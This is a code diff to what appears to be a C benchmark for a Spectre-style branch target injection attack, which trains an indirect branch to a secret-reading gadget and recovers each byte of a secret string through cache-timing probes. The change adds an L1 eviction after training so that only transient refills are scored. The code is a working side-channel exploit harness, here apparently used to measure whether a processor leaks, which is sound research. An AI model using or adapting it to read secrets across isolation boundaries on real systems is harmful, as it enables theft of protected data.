@@ -13,10 +13,13 @@
  * secret string and each byte is recovered from the probe argmax (canonical
  * readMemoryByte accumulation).
  *
- * Transient isolation: the probe array is evicted BEFORE training (a chase
- * between train and trigger perturbs GHR and kills the GHR-sensitive ITT
- * redirect).  The null arm trains to gadget_null, so a secret-index hit in the
- * attack arm but not the null arm is attributable to the gadget_secret path.
+ * Transient isolation: training the attacker site architecturally executes its
+ * gadget, so probe[secret] is evicted from L1D AFTER training and BEFORE the
+ * trigger with unrolled congruent loads (no branches, so the GHR-sensitive ITT
+ * redirect survives).  Scoring is L1-only: the inclusive L2 copy of the training
+ * residue remains, so only a transient L1 refill counts.  Without this, the
+ * architectural training touch alone would register a "leak" even on a core
+ * with no speculation.  The null arm trains to gadget_null for specificity.
  * A history preamble runs before both sites so ghr[13:0] matches at train/query.
  */
 #include "bench.h"
@@ -50,16 +53,16 @@ static void gadget_null(void) {
 
 __attribute__((noinline))
 static void benign(void) {
-  asm volatile("nop");
+  /* Minimal architectural call target: do nothing, just return. */
 }
 
 static void *tgt_attack;
 static void *tgt_victim;
 
-/* One injection round.  Eviction runs BEFORE training: the ITT injection is
- * GHR-sensitive and a capacity chase between train and trigger perturbs the
- * history enough to kill the redirect.  The null arm (gadget_null) controls
- * specificity, so the secret-index signal is attributable to the gadget path. */
+/* One injection round.  Eviction runs BEFORE training to clear the probe, and
+ * a GHR-preserving L1-line eviction runs AFTER training to strip the
+ * architectural training residue; only a transient L1 refill then scores.  The
+ * null arm (gadget_null) controls specificity. */
 static void inject_round(sc_alias_t *al, const sc_geom_t *g) {
   sc_evict_capacity(g);
   volatile uint8_t sink = (uint8_t)secret_str[leak_index];
@@ -71,6 +74,8 @@ static void inject_round(sc_alias_t *al, const sc_geom_t *g) {
     sc_hist_prime();
     al->a(&tgt_attack);
   }
+  sc_evict_l1_line(&probe_array[(uintptr_t)(uint8_t)secret_str[leak_index]
+                                * SC_PROBE_STRIDE], g);
   sc_hist_prime();
   al->b(&tgt_victim);
   sc_fence();
@@ -85,7 +90,7 @@ static int read_byte(int idx, sc_alias_t *al, const sc_geom_t *g,
   sc_score_reset(&atk);
   for (uint32_t t = 0; t < tries; t++) {
     inject_round(al, g);
-    sc_probe_array(probe_array, g, &atk, 0x2222 + t);
+    sc_probe_array_l1(probe_array, g, &atk, 0x2222 + t);
     atk.rounds++;
   }
   int best = sc_argmax(&atk);
@@ -125,7 +130,7 @@ int main(void) {
     sc_fence();
     gadget_secret();
     sc_fence();
-    sc_probe_array(probe_array, &g, &pos, 0xb0b + r);
+    sc_probe_array_l1(probe_array, &g, &pos, 0xb0b + r);
     pos.rounds++;
   }
   int pos_ok = pos.hits[expect] >= R / 2;
@@ -157,11 +162,11 @@ int main(void) {
     tgt_attack = (void *)gadget_secret;
     tgt_victim = (void *)benign;
     inject_round(&al, &g);
-    sc_probe_array(probe_array, &g, &atk, 0x2222 + r);
+    sc_probe_array_l1(probe_array, &g, &atk, 0x2222 + r);
     atk.rounds++;
     tgt_attack = (void *)gadget_null;
     inject_round(&al, &g);
-    sc_probe_array(probe_array, &g, &nul, 0x3333 + r);
+    sc_probe_array_l1(probe_array, &g, &nul, 0x3333 + r);
     nul.rounds++;
   }
   sc_decision_t d = sc_decide(&atk, &nul, expect, pos_ok);
